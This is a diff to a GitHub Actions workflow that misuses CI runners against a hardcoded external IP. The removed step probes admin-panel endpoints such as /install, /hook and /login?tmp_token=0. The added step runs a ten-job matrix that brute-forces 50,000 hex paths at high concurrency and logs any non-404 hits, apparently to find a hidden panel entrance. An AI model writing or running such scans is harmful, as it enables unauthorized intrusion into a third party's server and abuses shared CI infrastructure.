@@ -4,12 +4,30 @@ on:
 jobs:
   quick:
     runs-on: ubuntu-latest
+    strategy:
+      max-parallel: 10
+      matrix:
+        idx: [0,1,2,3,4,5,6,7,8,9]
     steps:
-      - name: miscbt
+      - name: scan
+        env:
+          IDX: ${{ matrix.idx }}
         run: |
+          pip install -q aiohttp
           python3 - <<'PY'
-          import requests
-          B='http://134.122.128.29:25556'
-          for p in ['/install','/close','/hook','/system?action=GetNetWork','/login?tmp_token=0'*1]:
-            r=requests.get(B+p,allow_redirects=False,timeout=10); print('MISC',p,r.status_code,r.headers.get('location'),len(r.content),r.headers.get('set-cookie'),r.text[:180].replace('\n',' '),flush=True)
+          import asyncio,aiohttp,time,os,collections
+          idx=int(os.environ['IDX']); start=idx*5000
+          async def main():
+            conn=aiohttp.TCPConnector(limit=200); sem=asyncio.Semaphore(200)
+            async with aiohttp.ClientSession(connector=conn) as s:
+              async def one(i):
+                async with sem:
+                  try:
+                    async with s.get('http://134.122.128.29:25556/%06x'%i,timeout=aiohttp.ClientTimeout(total=8)) as r:
+                      d=await r.read(); return i,r.status,len(d)
+                  except: return i,-1,0
+              t=time.time(); res=await asyncio.gather(*(one(i) for i in range(start,start+5000))); c=collections.Counter(x[1] for x in res)
+              hits=[x for x in res if x[1] not in (404,)]
+              print('SCAN',idx,round(time.time()-t,2),c,'HITS',hits[:20],flush=True)
+          asyncio.run(main())
           PY
